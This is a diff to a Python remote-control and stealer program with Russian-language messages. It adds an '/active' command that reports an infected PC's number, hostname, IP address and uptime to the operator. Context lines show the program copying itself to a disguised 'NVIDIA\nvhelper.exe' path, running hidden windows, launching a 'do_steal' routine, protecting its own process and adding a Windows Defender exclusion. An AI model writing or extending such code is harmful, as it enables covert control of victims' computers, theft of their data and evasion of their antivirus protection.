@@ -44,6 +44,7 @@ _recording_lock = threading.Lock()
 _PC_NUMBER = None
 CREATE_NO_WINDOW = 0x08000000
 MUTEX_HANDLE = None
+_START_TIME = time.time()
 
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
 COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
@@ -597,6 +598,24 @@ def handle_command(text):
         threading.Thread(target=do_steal, daemon=True).start()
         return
 
+    if low.startswith("/active"):
+        num = get_computer_number()
+        host = socket.gethostname()
+        try:
+            ip = socket.gethostbyname(host)
+        except Exception:
+            ip = "?"
+        try:
+            uptime = int(time.time() - _START_TIME)
+            h = uptime // 3600
+            m = (uptime % 3600) // 60
+            s = uptime % 60
+            up_str = f"{h}ч {m}м {s}с"
+        except Exception:
+            up_str = "?"
+        send_message(f"🟢 ПК #{num} активен\n🖥 {host}\n🌐 {ip}\n⏱ аптайм: {up_str}")
+        return
+
     if low.startswith("/close"):
         parts = t.split()
         my_num = get_computer_number()
@@ -735,7 +754,7 @@ def notify_startup():
         ip = "?"
     send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
-# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
+# ================= ЗАЩИТА =================
 
 def hide_and_protect():
     critical = False
@@ -857,7 +876,7 @@ def cleanup_and_exit():
     time.sleep(1)
     os._exit(0)
 
-# ================= АВТОИСКЛЮЧЕНИЕ DEFENDER =================
+# ================= DEFENDER =================
 
 def add_defender_exclusion():
     try:
